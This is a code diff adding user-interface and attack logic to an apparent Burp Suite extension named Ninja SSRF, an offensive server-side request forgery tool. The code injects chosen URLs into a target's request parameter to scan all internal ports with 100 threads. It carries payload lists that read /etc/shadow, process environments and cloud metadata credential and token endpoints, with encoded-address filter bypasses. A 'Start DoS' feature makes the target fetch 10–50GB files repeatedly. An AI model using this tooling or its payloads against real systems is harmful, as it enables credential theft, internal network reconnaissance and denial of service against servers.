+            attackTargetLabel = new JLabel();
+            attackTargetLabel.setFont(attackTargetLabel.getFont().deriveFont(Font.BOLD));
+            header.add(attackTargetLabel, BorderLayout.CENTER);
+
+            JPanel controls = new JPanel(new FlowLayout(FlowLayout.RIGHT, 4, 0));
+            JButton stopBtn = new JButton("Stop");
+            stopBtn.addActionListener(e -> {
+                stopRequested = true;
+                if (scanExecutor != null) {
+                    scanExecutor.shutdownNow();
+                }
+            });
+            JButton fitBtn = new JButton("Maximize");
+            fitBtn.addActionListener(e -> {
+                Dimension screen = Toolkit.getDefaultToolkit().getScreenSize();
+                int w = Math.max(800, screen.width - 80);
+                int h = Math.max(600, screen.height - 120);
+                attackDialog.setSize(w, h);
+                attackDialog.setLocationRelativeTo(null);
+            });
+            JButton closeBtn = new JButton("Close");
+            closeBtn.addActionListener(e -> attackDialog.setVisible(false));
+            controls.add(stopBtn);
+            controls.add(fitBtn);
+            controls.add(closeBtn);
+            header.add(controls, BorderLayout.EAST);
+
+            attackDialog.add(header, BorderLayout.NORTH);
+
+            attackTableModel = new AttackTableModel();
+            attackTable = new JTable(attackTableModel);
+            attackTable.setSelectionMode(ListSelectionModel.SINGLE_SELECTION);
+            JScrollPane tableScroll = new JScrollPane(attackTable);
+            tableScroll.setBorder(BorderFactory.createTitledBorder("Attack requests"));
+
+            attackRequestArea = new JTextArea(10, 60);
+            attackRequestArea.setEditable(false);
+            attackRequestArea.setFont(new Font("Monospaced", Font.PLAIN, 12));
+            JScrollPane reqScroll = new JScrollPane(attackRequestArea);
+            reqScroll.setBorder(BorderFactory.createTitledBorder("Request"));
+
+            attackResponseArea = new JTextArea(10, 60);
+            attackResponseArea.setEditable(false);
+            attackResponseArea.setFont(new Font("Monospaced", Font.PLAIN, 12));
+            JScrollPane respScroll = new JScrollPane(attackResponseArea);
+            respScroll.setBorder(BorderFactory.createTitledBorder("Response"));
+
+            // Align request/response horizontally, similar to Burp Intruder
+            JSplitPane detailSplit = new JSplitPane(JSplitPane.HORIZONTAL_SPLIT, reqScroll, respScroll);
+            detailSplit.setResizeWeight(0.5);
+
+            // Table on top, request/response below
+            JSplitPane mainSplit = new JSplitPane(JSplitPane.VERTICAL_SPLIT, tableScroll, detailSplit);
+            mainSplit.setResizeWeight(0.4);
+
+            attackDialog.add(mainSplit, BorderLayout.CENTER);
+
+            attackTable.getSelectionModel().addListSelectionListener(e -> {
+                if (!e.getValueIsAdjusting()) {
+                    updateAttackDetailFromSelection();
+                }
+            });
+
+            attackDialog.setSize(900, 600);
+            attackDialog.setResizable(true);
+        }
+
+        if (attackTableModel != null) {
+            attackTableModel.clear();
+        }
+        if (attackRequestArea != null) {
+            attackRequestArea.setText("");
+        }
+        if (attackResponseArea != null) {
+            attackResponseArea.setText("");
+        }
+
+        if (attackTargetLabel != null) {
+            String label = String.format("%s://%s ports %d-%d", scheme, host, startPort, endPort);
+            attackTargetLabel.setText(label);
+        }
+
+        if (!attackDialog.isVisible()) {
+            attackDialog.setLocationRelativeTo(SwingUtilities.getWindowAncestor(this));
+            attackDialog.setVisible(true);
+        } else {
+            attackDialog.toFront();
+        }
+    }
+
+    /**
+     * Ensure the DoS via heavy file configuration UI exists.
+     * This reuses a JDialog container but its content pane is embedded as a tab
+     * in the main Ninja SSRF tab (similar to the Internal/XSPA config).
+     */
+    private void ensureDosConfigDialog() {
+        if (dosConfigDialog != null) return;
+
+        java.awt.Window owner = SwingUtilities.getWindowAncestor(this);
+        dosConfigDialog = new JDialog(owner, "DoS via heavy file configuration", Dialog.ModalityType.MODELESS);
+
+        JPanel root = new JPanel(new BorderLayout(10, 10));
+        root.setBorder(BorderFactory.createEmptyBorder(10, 10, 10, 10));
+        dosConfigDialog.setContentPane(root);
+
+        // Header: target label (close handled by parent tab)
+        dosTargetLabel = new JLabel();
+        dosTargetLabel.setFont(dosTargetLabel.getFont().deriveFont(Font.BOLD));
+        JPanel header = new JPanel(new BorderLayout(5, 5));
+        header.add(dosTargetLabel, BorderLayout.CENTER);
+        root.add(header, BorderLayout.NORTH);
+
+        JPanel form = new JPanel(new GridBagLayout());
+        GridBagConstraints gc = new GridBagConstraints();
+        gc.insets = new Insets(4, 4, 4, 4);
+        gc.anchor = GridBagConstraints.WEST;
+        gc.gridx = 0; gc.gridy = 0;
+
+        // Heavy file selection (URLs only, no labels; URLs are fully URL-encoded)
+        form.add(new JLabel("Heavy file URL:"), gc);
+        gc.gridx = 1;
+        dosFileCombo = new JComboBox<>(new String[] {
+                "https://mmatechnical.com/Download/Download-Test-File/%28MMA%29-10GB.zip",
+                "https://mmatechnical.com/Download/Download-Test-File/%28MMA%29-50GB.zip",
+                "https://ash-speed.hetzner.com/10GB.bin"
+        });
+        form.add(dosFileCombo, gc);
+
+        // Threads
+        gc.gridx = 0; gc.gridy++;
+        form.add(new JLabel("Threads (max 100):"), gc);
+        gc.gridx = 1;
+        dosThreadsSpinner = new JSpinner(new SpinnerNumberModel(50, 1, 100, 1));
+        form.add(dosThreadsSpinner, gc);
+
+        // Max requests
+        gc.gridx = 0; gc.gridy++;
+        form.add(new JLabel("Max requests:"), gc);
+        gc.gridx = 1;
+        dosMaxRequestsSpinner = new JSpinner(new SpinnerNumberModel(1000, 1, Integer.MAX_VALUE, 1));
+        form.add(dosMaxRequestsSpinner, gc);
+
+        // Start button
+        gc.gridx = 0; gc.gridy++;
+        gc.gridwidth = 2;
+        gc.anchor = GridBagConstraints.CENTER;
+        JButton startBtn = new JButton("Start DoS");
+        startBtn.addActionListener(e -> startDosAttack());
+        form.add(startBtn, gc);
+
+        root.add(form, BorderLayout.CENTER);
+        dosConfigDialog.setPreferredSize(new Dimension(650, 220));
+        dosConfigDialog.pack();
+    }
+
+    /**
+     * Ensure the Internal file/metadata configuration UI exists.
+     * This reuses a JDialog container but its content pane is embedded as a tab
+     * in the main Ninja SSRF tab (similar to the Internal/XSPA and DoS configs).
+     */
+    private void ensureFileConfigDialog() {
+        if (fileConfigDialog != null) return;
+
+        java.awt.Window owner = SwingUtilities.getWindowAncestor(this);
+        fileConfigDialog = new JDialog(owner, "Internal file / metadata configuration", Dialog.ModalityType.MODELESS);
+
+        JPanel root = new JPanel(new BorderLayout(10, 10));
+        root.setBorder(BorderFactory.createEmptyBorder(10, 10, 10, 10));
+        fileConfigDialog.setContentPane(root);
+
+        // Header: target label
+        fileTargetLabel = new JLabel();
+        fileTargetLabel.setFont(fileTargetLabel.getFont().deriveFont(Font.BOLD));
+        JPanel header = new JPanel(new BorderLayout(5, 5));
+        header.add(fileTargetLabel, BorderLayout.CENTER);
+        root.add(header, BorderLayout.NORTH);
+
+        // Left: Payloads list with Load from file and custom add
+        JPanel leftPanel = new JPanel(new BorderLayout(8, 8));
+        leftPanel.setBorder(BorderFactory.createTitledBorder("Payloads"));
+        String[] presets = new String[] {
+                // Linux/Unix files
+                "file:///etc/passwd",
+                "file:///etc/shadow",
+                "file:///etc/hosts",
+                "file:///proc/self/environ",
+                "file:///proc/self/cmdline",
+                // Windows files
+                "file://C:/Windows/win.ini",
+                "file://C:/Windows/System32/drivers/etc/hosts",
+                // Localhost HTTP / common services
+                "http://127.0.0.1/",
+                "http://127.0.0.1:80/",
+                "http://127.0.0.1:8080/",
+                "http://127.0.0.1:8000/",
+                "http://127.0.0.1:2375/version",              // Docker API
+                "http://127.0.0.1:5601/",                     // Kibana
+                "http://127.0.0.1:9200/_cat/indices",         // Elasticsearch
+                "http://127.0.0.1:2379/version",              // etcd version
+                "http://127.0.0.1:2379/v2/keys/?recursive=true", // etcd keys
+                // AWS metadata (from SSRF-Cloud-Instances.md)
+                "http://169.254.169.254/latest/meta-data/",
+                "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+                "http://169.254.169.254/latest/user-data",
+                "http://169.254.169.254/latest/dynamic/instance-identity/document",
+                "http://instance-data",
+                "http://169.254.169.254.nip.io/",
+                "http://2852039166/latest/meta-data/",
+                "http://[fd00:ec2::254]/latest/meta-data/",
+                // GCP metadata
+                "http://169.254.169.254/computeMetadata/v1/",
+                "http://metadata.google.internal/computeMetadata/v1/",
+                "http://metadata.google.internal/computeMetadata/v1/instance/hostname",
+                "http://metadata.google.internal/computeMetadata/v1/project/project-id",
+                "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+                // DigitalOcean metadata
+                "http://169.254.169.254/metadata/v1/",
+                "http://169.254.169.254/metadata/v1.json",
+                // Azure metadata
+                "http://169.254.169.254/metadata/instance?api-version=2017-04-02",
+                // Oracle Cloud metadata
+                "http://192.0.0.192/latest/meta-data/",
+                "http://192.0.0.192/latest/user-data/",
+                // Alibaba metadata
+                "http://100.100.100.200/latest/meta-data/",
+                "http://100.100.100.200/latest/meta-data/instance-id",
+                // Hetzner Cloud metadata
+                "http://169.254.169.254/hetzner/v1/metadata",
+                "http://169.254.169.254/hetzner/v1/metadata/hostname",
+                // Rancher metadata
+                "http://rancher-metadata/2015-12-19/version",
+                // Docker HTTP API on localhost
+                "http://127.0.0.1:2375/v1.24/containers/json",
+                // Java / framework tricks
+                "netdoc:///etc/passwd",
+                "file://////etc/passwd"
+        };
+        fileTargetsModel = new DefaultListModel<>();
+        for (String p : presets) {
+            fileTargetsModel.addElement(p);
+        }
+        fileTargetsList = new JList<>(fileTargetsModel);
+        fileTargetsList.setVisibleRowCount(16);
+        fileTargetsList.setSelectionMode(ListSelectionModel.MULTIPLE_INTERVAL_SELECTION);
+        JScrollPane targetScroll = new JScrollPane(fileTargetsList);
+        leftPanel.add(targetScroll, BorderLayout.CENTER);
+
+        JPanel payloadToolbar = new JPanel(new FlowLayout(FlowLayout.LEFT, 6, 6));
+        JButton loadFileBtn = new JButton("Load from file…");
+        loadFileBtn.addActionListener(e -> {
+            JFileChooser fc = new JFileChooser();
+            fc.setDialogTitle("Select payload file (one URL/payload per line)");
+            if (fc.showOpenDialog(fileConfigDialog) != JFileChooser.APPROVE_OPTION) return;
+            File f = fc.getSelectedFile();
+            if (f == null || !f.isFile()) return;
+            try (BufferedReader r = Files.newBufferedReader(f.toPath(), StandardCharsets.UTF_8)) {
+                String line;
+                int added = 0;
+                while ((line = r.readLine()) != null) {
+                    line = line.trim();
+                    if (line.isEmpty() || line.startsWith("#")) continue;
+                    fileTargetsModel.addElement(line);
+                    added++;
+                }
+                if (added > 0) {
+                    JOptionPane.showMessageDialog(fileConfigDialog,
+                            "Added " + added + " payload(s) from file.",
+                            "Ninja SSRF", JOptionPane.INFORMATION_MESSAGE);
+                }
+            } catch (Exception ex) {
+                JOptionPane.showMessageDialog(fileConfigDialog,
+                        "Could not read file: " + ex.getMessage(),
+                        "Ninja SSRF", JOptionPane.ERROR_MESSAGE);
+            }
+        });
+        payloadToolbar.add(loadFileBtn);
+        fileCustomTargetField = new JTextField(28);
+        JButton addTargetBtn = new JButton("Add");
+        addTargetBtn.addActionListener(ev -> {
+            String v = fileCustomTargetField.getText();
+            if (v != null) v = v.trim();
+            if (v != null && !v.isEmpty()) {
+                fileTargetsModel.addElement(v);
+                fileCustomTargetField.setText("");
+            }
+        });
+        payloadToolbar.add(new JLabel("Custom:"));
+        payloadToolbar.add(fileCustomTargetField);
+        payloadToolbar.add(addTargetBtn);
+        leftPanel.add(payloadToolbar, BorderLayout.SOUTH);
+
+        // Right: Options with spacing
+        JPanel rightConfig = new JPanel();
+        rightConfig.setLayout(new BoxLayout(rightConfig, BoxLayout.Y_AXIS));
+        rightConfig.setBorder(BorderFactory.createTitledBorder("Options"));
+
+        fileTryAllCheck = new JCheckBox("Try all payloads");
+        rightConfig.add(fileTryAllCheck);
+        rightConfig.add(Box.createVerticalStrut(14));
+
+        JPanel bypassRow = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        bypassRow.add(new JLabel("Ninja Bypasses:"));
+        JComboBox<String> fileBypassCombo = new JComboBox<>(NinjaBypassConfig.getBypassOptions());
+        fileBypassCombo.setSelectedItem(NinjaBypassConfig.getCurrentBypass());
+        fileBypassCombo.addActionListener(ev -> NinjaBypassConfig.setCurrentBypass((String) fileBypassCombo.getSelectedItem()));
+        bypassRow.add(fileBypassCombo);
+        rightConfig.add(bypassRow);
+        rightConfig.add(Box.createVerticalStrut(14));
+
+        JPanel threadsRow = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        threadsRow.add(new JLabel("Threads (max 100):"));
+        fileThreadsSpinner = new JSpinner(new SpinnerNumberModel(20, 1, 100, 1));
+        threadsRow.add(fileThreadsSpinner);
+        rightConfig.add(threadsRow);
+        rightConfig.add(Box.createVerticalStrut(10));
+
+        JPanel maxReqRow = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        maxReqRow.add(new JLabel("Max requests:"));
+        fileMaxRequestsSpinner = new JSpinner(new SpinnerNumberModel(200, 1, Integer.MAX_VALUE, 1));
+        maxReqRow.add(fileMaxRequestsSpinner);
+        rightConfig.add(maxReqRow);
+        rightConfig.add(Box.createVerticalStrut(18));
+
+        JButton startBtn = new JButton("Start file/metadata attack");
+        startBtn.addActionListener(ev -> startFileAttack());
+        rightConfig.add(startBtn);
+
+        JSplitPane split = new JSplitPane(JSplitPane.HORIZONTAL_SPLIT, leftPanel, rightConfig);
+        split.setResizeWeight(0.6);
+        split.setDividerLocation(420);
+        root.add(split, BorderLayout.CENTER);
+        fileConfigDialog.setPreferredSize(new Dimension(720, 420));
+        fileConfigDialog.pack();
+    }
+
+    /**
+     * Expose the Internal/XSPA configuration panel so the parent tab can host
+     * it as a dedicated tab next to Analysis and Attacks.
+     */
+    public JComponent getInternalConfigPanel() {
+        ensureConfigDialog();
+        return (JComponent) configDialog.getContentPane();
+    }
+
+    /**
+     * Expose the DoS/Heavy-file configuration panel so the parent tab can host
+     * it as a dedicated tab next to Analysis and Attacks.
+     */
+    public JComponent getDosConfigPanel() {
+        ensureDosConfigDialog();
+        return (JComponent) dosConfigDialog.getContentPane();
+    }
+
+    /**
+     * Expose the Internal file/metadata configuration panel so the parent tab can host
+     * it as a dedicated tab next to Analysis and Attacks.
+     */
+    public JComponent getFileConfigPanel() {
+        ensureFileConfigDialog();
+        return (JComponent) fileConfigDialog.getContentPane();
+    }
+
+    /**
+     * Called when the Internal/XSPA configuration sub-tab is closed from the parent.
+     * Stops any running scan and disposes the configuration dialog so memory can be reclaimed.
+     */
+    public void onInternalConfigClosed() {
+        stopRequested = true;
+        if (scanExecutor != null) {
+            scanExecutor.shutdownNow();
+            scanExecutor = null;
+        }
+        scanRunning = false;
+        if (attackLogArea != null) {
+            attackLogArea.setText("");
+        }
+        if (portResultModel != null) {
+            portResultModel.clear();
+        }
+        if (configDialog != null) {
+            configDialog.setVisible(false);
+            configDialog.dispose();
+            configDialog = null;
+        }
+    }
+
+    /**
+     * Called when the DoS/Heavy-file configuration sub-tab is closed from the parent.
+     * Stops any running DoS attack and disposes its configuration dialog.
+     */
+    public void onDosConfigClosed() {
+        dosStopRequested = true;
+        if (dosExecutor != null) {
+            dosExecutor.shutdownNow();
+            dosExecutor = null;
+        }
+        if (dosAttackDialog != null) {
+            dosAttackDialog.setVisible(false);
+            dosAttackDialog.dispose();
+            dosAttackDialog = null;
+        }
+        if (dosConfigDialog != null) {
+            dosConfigDialog.setVisible(false);
+            dosConfigDialog.dispose();
+            dosConfigDialog = null;
+        }
+    }
+
+    /**
+     * Called when the Internal files / Metadata configuration sub-tab is closed from the parent.
+     * Stops any running file/metadata attack and disposes its configuration dialog.
+     */
+    public void onFileConfigClosed() {
+        fileStopRequested = true;
+        if (fileExecutor != null) {
+            fileExecutor.shutdownNow();
+            fileExecutor = null;
+        }
+        if (fileAttackDialog != null) {
+            fileAttackDialog.setVisible(false);
+            fileAttackDialog.dispose();
+            fileAttackDialog = null;
+        }
+        if (fileConfigDialog != null) {
+            fileConfigDialog.setVisible(false);
+            fileConfigDialog.dispose();
+            fileConfigDialog = null;
+        }
+    }
+
+    private enum DetectionMode {
+        STATUS, BODY, TIME, LENGTH
+    }
+
+    private static class ScanSample {
+        final int port;
+        final int status;
+        final long elapsedMs;
+        final int length;
+        final String bodyHash;
+
+        ScanSample(int port, int status, long elapsedMs, int length, String bodyHash) {
+            this.port = port;
+            this.status = status;
+            this.elapsedMs = elapsedMs;
+            this.length = length;
+            this.bodyHash = bodyHash;
+        }
+    }
+
+    /**
+        * Run either Internal Port enumeration or XSPA based on the current configuration
+        * in the internal/XSPA panel. Uses the chosen detection logic and only records
+        * ports that deviate from the dominant (closed) pattern.
+        */
+    private void runInternalOrXspaScan() {
+        if (attackLogArea == null) return;
+        int targetIdx = targetCombo.getSelectedIndex();
+        if (targetIdx < 0 || targetIdx >= targets.size()) {
+            SwingUtilities.invokeLater(() -> JOptionPane.showMessageDialog(this,
+                    "Select a target first in the Attacks tab.",
+                    "Ninja SSRF", JOptionPane.INFORMATION_MESSAGE));
+            return;
+        }
+
+        SSRFCandidate c = targets.get(targetIdx);
+        IHttpRequestResponse baseMsg = c.getMessageInfo();
+        if (baseMsg == null || baseMsg.getRequest() == null) {
+            SwingUtilities.invokeLater(() -> attackLogArea.append("No base request available for this target.\n"));
+            return;
+        }
+
+        String paramName = c.getParamName();
+        if (paramName == null || paramName.isEmpty()) {
+            SwingUtilities.invokeLater(() -> attackLogArea.append("No parameter name associated with this SSRF candidate; cannot inject.\n"));
+            return;
+        }
+
+        final boolean internal = rbInternalEnum.isSelected();
+        String host;
+        if (internal) {
+            host = rbInternal127.isSelected() ? "127.0.0.1" : "localhost";
+        } else {
+            host = xspaHostField.getText().trim();
+            if (host.isEmpty()) {
+                SwingUtilities.invokeLater(() -> JOptionPane.showMessageDialog(this,
+                        "Please enter a domain or IP for XSPA.",
+                        "Ninja SSRF", JOptionPane.WARNING_MESSAGE));
+                return;
+            }
+        }
+
+        // Base host before per-request bypass transformations
+        final String baseHost = host;
+        String displayHost = NinjaBypassConfig.applyToHost(baseHost);
+
+        String scheme = rbHttp.isSelected() ? "http" : "https";
+
+        DetectionMode mode;
+        if (rbDetBody.isSelected()) {
+            mode = DetectionMode.BODY;
+        } else if (rbDetTime.isSelected()) {
+            mode = DetectionMode.TIME;
+        } else if (rbDetLength.isSelected()) {
+            mode = DetectionMode.LENGTH;
+        } else {
+            mode = DetectionMode.STATUS;
+        }
+
+        // Capture values for use in lambdas
+        final String targetHost = displayHost;
+        final String targetScheme = scheme;
+        final DetectionMode targetMode = mode;
+
+        SwingUtilities.invokeLater(() -> {
+            // Clear previous log and results
+            attackLogArea.setText("");
+            if (portResultModel != null) {
+                portResultModel.clear();
+            }
+            attackLogArea.append("Starting " + (internal ? "Internal Port enumeration" : "XSPA") +
+                    " against host " + targetHost + " using " + targetScheme.toUpperCase() + " and " + targetMode + " detection.\n");
+        });
+
+        // Guard: avoid multiple scans at once
+        synchronized (this) {
+            if (scanRunning) {
+                SwingUtilities.invokeLater(() -> attackLogArea.append("A scan is already running. Please stop it before starting a new one.\n"));
+                return;
+            }
+            scanRunning = true;
+            stopRequested = false;
+        }
+
+        List<ScanSample> samples = Collections.synchronizedList(new ArrayList<>());
+        byte[] baseReq = baseMsg.getRequest();
+
+        // 100-thread pool for very fast port enumeration (user-tunable if needed)
+        scanExecutor = Executors.newFixedThreadPool(100);
+        int startPort = 1;
+        int endPort = 65535;
+        try {
+            if (portStartField != null) {
+                startPort = Math.max(1, Integer.parseInt(portStartField.getText().trim()));
+            }
+        } catch (NumberFormatException ignored) { startPort = 1; }
+        try {
+            if (portEndField != null) {
+                endPort = Math.min(65535, Integer.parseInt(portEndField.getText().trim()));
+            }
+        } catch (NumberFormatException ignored) { endPort = 65535; }
+        if (endPort < startPort) {
+            int tmp = startPort;
+            startPort = endPort;
+            endPort = tmp;
+        }
+
+        // Open Intruder-style attack window showing each request in a table
+        final int fStartPort = startPort;
+        final int fEndPort = endPort;
+        final String fHost = targetHost;
+        final String fScheme = targetScheme;
+        final String fBaseHost = baseHost;
+        SwingUtilities.invokeLater(() -> openAttackDialog(fScheme, fHost, fStartPort, fEndPort));
+
+        for (int port = startPort; port <= endPort; port++) {
+            final int p = port;
+            scanExecutor.submit(() -> {
+                if (stopRequested) return;
+                String effectiveHost = NinjaBypassConfig.applyToHostForPort(fBaseHost, fStartPort, p);
+                String injected = targetScheme + "://" + effectiveHost + ":" + p + "/";
+                try {
+                    IParameter origParam = helpers.getRequestParameter(baseReq, paramName);
+                    if (origParam == null) {
+                        SwingUtilities.invokeLater(() -> attackLogArea.append("Could not find parameter '" + paramName + "' in base request.\n"));
+                        return;
+                    }
+                    IParameter newParam = helpers.buildParameter(origParam.getName(), injected, origParam.getType());
+                    byte[] scanReq = helpers.updateParameter(baseReq, newParam);
+
+                    long startNs = System.nanoTime();
+                    IHttpRequestResponse respMsg = callbacks.makeHttpRequest(baseMsg.getHttpService(), scanReq);
+                    long elapsedMs = (System.nanoTime() - startNs) / 1_000_000L;
+
+                    int statusCode = -1;
+                    int bodyLen = 0;
+                    String bodyHash = "";
+                    byte[] respBytes = null;
+                    if (respMsg != null && respMsg.getResponse() != null) {
+                        respBytes = respMsg.getResponse();
+                        try {
+                            burp.IResponseInfo ri = helpers.analyzeResponse(respBytes);
+                            statusCode = ri.getStatusCode();
+                            int bodyOff = ri.getBodyOffset();
+                            bodyLen = respBytes.length - bodyOff;
+                            String bodyText = helpers.bytesToString(respBytes).substring(bodyOff);
+                            if (bodyText.length() > 512) {
+                                bodyText = bodyText.substring(0, 512);
+                            }
+                            bodyHash = Integer.toHexString(bodyText.hashCode());
+                        } catch (Exception ex) {
+                            bodyHash = "ERR";
+                        }
+                    }
+
+                    ScanSample sample = new ScanSample(p, statusCode, elapsedMs, bodyLen, bodyHash);
+                    samples.add(sample);
+
+                    final int fStatusCode = statusCode;
+                    final long fElapsedMs = elapsedMs;
+                    final int fBodyLen = bodyLen;
+                    final int fPort = p;
+                    final String fUrl = injected;
+                    final byte[] fReq = scanReq != null ? scanReq.clone() : null;
+                    final byte[] fResp = respBytes != null ? respBytes.clone() : null;
+
+                    SwingUtilities.invokeLater(() -> {
+                        attackLogArea.append(
+                                "Port " + fPort + " -> status=" + fStatusCode +
+                                        " time=" + fElapsedMs + "ms len=" + fBodyLen + "\n");
+                        recordAttackRequest(fPort, fUrl, fStatusCode, fElapsedMs, fBodyLen, fReq, fResp);
+                    });
+                } catch (Exception ex) {
+                    final String msgErr = ex.getMessage();
+                    final int fPortErr = p;
+                    SwingUtilities.invokeLater(() -> attackLogArea.append(
+                            "Error scanning port " + fPortErr + ": " + msgErr + "\n"));
+                }
+            });
+        }
+
+        scanExecutor.shutdown();
+        try {
+            scanExecutor.awaitTermination(Long.MAX_VALUE, TimeUnit.MILLISECONDS);
+        } catch (InterruptedException ignored) {
+            // interruption can happen on stop; just proceed with whatever samples we have
+        } finally {
+            scanExecutor = null;
+        }
+
+        // If user requested stop, just log and exit without computing detections
+        if (stopRequested) {
+            SwingUtilities.invokeLater(() -> attackLogArea.append("Scan stopped by user.\n"));
+            scanRunning = false;
+            return;
+        }
+
+        // Decide baseline (closed) and open ports based on selected detection mode
+        List<ScanSample> opens = new ArrayList<>();
+        switch (mode) {
+            case STATUS:
+                Map<Integer, Integer> statusCounts = new HashMap<>();
+                for (ScanSample s : samples) {
+                    statusCounts.merge(s.status, 1, Integer::sum);
+                }
+                int baselineStatus = samples.isEmpty() ? -1 :
+                        statusCounts.entrySet().stream().max(Map.Entry.comparingByValue()).get().getKey();
+                for (ScanSample s : samples) {
+                    if (s.status != baselineStatus) {
+                        opens.add(s);
+                    }
+                }
+                break;
+            case BODY:
+                Map<String, Integer> bodyCounts = new HashMap<>();
+                for (ScanSample s : samples) {
+                    bodyCounts.merge(s.bodyHash, 1, Integer::sum);
+                }
+                String baselineHash = samples.isEmpty() ? "" :
+                        bodyCounts.entrySet().stream().max(Map.Entry.comparingByValue()).get().getKey();
+                for (ScanSample s : samples) {
+                    if (!s.bodyHash.equals(baselineHash)) {
+                        opens.add(s);
+                    }
+                }
+                break;
+            case TIME:
+                Map<Integer, Integer> timeBuckets = new HashMap<>();
+                for (ScanSample s : samples) {
+                    int bucket = (int) (s.elapsedMs / 200); // 200ms buckets
+                    timeBuckets.merge(bucket, 1, Integer::sum);
+                }
+                int baselineBucket = samples.isEmpty() ? 0 :
+                        timeBuckets.entrySet().stream().max(Map.Entry.comparingByValue()).get().getKey();
+                for (ScanSample s : samples) {
+                    int bucket = (int) (s.elapsedMs / 200);
+                    if (bucket != baselineBucket) {
+                        opens.add(s);
+                    }
+                }
+                break;
+            case LENGTH:
+                Map<Integer, Integer> lenCounts = new HashMap<>();
+                for (ScanSample s : samples) {
+                    lenCounts.merge(s.length, 1, Integer::sum);
+                }
+                int baselineLen = samples.isEmpty() ? 0 :
+                        lenCounts.entrySet().stream().max(Map.Entry.comparingByValue()).get().getKey();
+                for (ScanSample s : samples) {
+                    if (s.length != baselineLen) {
+                        opens.add(s);
+                    }
+                }
+                break;
+        }
+
+        // Push open ports into result table
+        SwingUtilities.invokeLater(() -> {
+            for (ScanSample s : opens) {
+                String note;
+                switch (mode) {
+                    case STATUS:
+                        note = "status=" + s.status;
+                        break;
+                    case BODY:
+                        note = "body hash=" + s.bodyHash;
+                        break;
+                    case TIME:
+                        note = "time=" + s.elapsedMs + "ms";
+                        break;
+                    case LENGTH:
+                        note = "len=" + s.length;
+                        break;
+                    default:
+                        note = "";
+                }
+                recordOpenPort(s.port, note);
+            }
+            attackLogArea.append("Scan complete. Open/suspicious ports shown in the Results table.\n");
+            scanRunning = false;
+        });
+    }
+
+    private void ensureConfigDialog() {
+        if (configDialog != null) return;
+
+        java.awt.Window owner = SwingUtilities.getWindowAncestor(this);
+        configDialog = new JDialog(owner, "Internal Port enumeration / XSPA configuration", Dialog.ModalityType.MODELESS);
+
+        JPanel root = new JPanel(new BorderLayout(10, 10));
+        root.setBorder(BorderFactory.createEmptyBorder(10, 10, 10, 10));
+        configDialog.setContentPane(root);
+
+        // Target label + Close button in a header bar
+        configTargetLabel = new JLabel();
+        configTargetLabel.setFont(configTargetLabel.getFont().deriveFont(Font.BOLD));
+        JPanel header = new JPanel(new BorderLayout(5, 5));
+        header.add(configTargetLabel, BorderLayout.CENTER);
+        JButton closeConfigBtn = new JButton("Close");
+        closeConfigBtn.addActionListener(e -> {
+            java.awt.Component parent = SwingUtilities.getAncestorOfClass(NinjaSSRFTab.class, NinjaSSRFAttackTab.this);
+            if (parent instanceof NinjaSSRFTab) {
+                ((NinjaSSRFTab) parent).closeInternalConfigTab();
+            }
+        });
+        header.add(closeConfigBtn, BorderLayout.EAST);
+        root.add(header, BorderLayout.NORTH);
+
+        // Center: config form (left) + results (right)
+        JPanel configForm = new JPanel(new GridBagLayout());
+        GridBagConstraints gc = new GridBagConstraints();
+        gc.insets = new Insets(4, 4, 4, 4);
+        gc.anchor = GridBagConstraints.WEST;
+        gc.gridx = 0; gc.gridy = 0;
+
+        // Attack type
+        configForm.add(new JLabel("Attack type:"), gc);
+        gc.gridx = 1;
+        rbInternalEnum = new JRadioButton("Internal port enumeration", true);
+        rbXspa = new JRadioButton("XSPA (external host)");
+        ButtonGroup grpType = new ButtonGroup();
+        grpType.add(rbInternalEnum);
+        grpType.add(rbXspa);
+        JPanel typePanel = new JPanel(new GridLayout(2, 1, 2, 2));
+        typePanel.add(rbInternalEnum);
+        typePanel.add(rbXspa);
+        configForm.add(typePanel, gc);
+
+        // Internal host options
+        gc.gridx = 0; gc.gridy++;
+        configForm.add(new JLabel("Internal host:"), gc);
+        gc.gridx = 1;
+        rbInternal127 = new JRadioButton("127.0.0.1", true);
+        rbInternalLocalhost = new JRadioButton("localhost");
+        ButtonGroup grpInternalHost = new ButtonGroup();
+        grpInternalHost.add(rbInternal127);
+        grpInternalHost.add(rbInternalLocalhost);
+        JPanel internalHostPanel = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        internalHostPanel.add(rbInternal127);
+        internalHostPanel.add(rbInternalLocalhost);
+        configForm.add(internalHostPanel, gc);
+
+        // XSPA host
+        gc.gridx = 0; gc.gridy++;
+        configForm.add(new JLabel("XSPA host (domain/IP):"), gc);
+        gc.gridx = 1;
+        xspaHostField = new JTextField(18);
+        configForm.add(xspaHostField, gc);
+
+        // Scheme
+        gc.gridx = 0; gc.gridy++;
+        configForm.add(new JLabel("Scheme:"), gc);
+        gc.gridx = 1;
+        rbHttp = new JRadioButton("http", true);
+        rbHttps = new JRadioButton("https");
+        ButtonGroup grpScheme = new ButtonGroup();
+        grpScheme.add(rbHttp);
+        grpScheme.add(rbHttps);
+        JPanel schemePanel = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        schemePanel.add(rbHttp);
+        schemePanel.add(rbHttps);
+        configForm.add(schemePanel, gc);
+
+        // Port range
+        gc.gridx = 0; gc.gridy++;
+        configForm.add(new JLabel("Port range:"), gc);
+        gc.gridx = 1;
+        JPanel portPanel = new JPanel(new FlowLayout(FlowLayout.LEFT, 4, 0));
+        portStartField = new JTextField("1", 5);
+        portEndField = new JTextField("65535", 6);
+        portPanel.add(new JLabel("From"));
+        portPanel.add(portStartField);
+        portPanel.add(new JLabel("to"));
+        portPanel.add(portEndField);
+        configForm.add(portPanel, gc);
+
+        // Ninja Bypasses (shared across all configuration windows)
+        gc.gridx = 0; gc.gridy++;
+        configForm.add(new JLabel("Ninja Bypasses:"), gc);
+        gc.gridx = 1;
+        ninjaBypassesCombo = new JComboBox<>(NinjaBypassConfig.getBypassOptions());
+        ninjaBypassesCombo.setSelectedItem(NinjaBypassConfig.getCurrentBypass());
+        ninjaBypassesCombo.addActionListener(e -> NinjaBypassConfig.setCurrentBypass((String) ninjaBypassesCombo.getSelectedItem()));
+        configForm.add(ninjaBypassesCombo, gc);
+
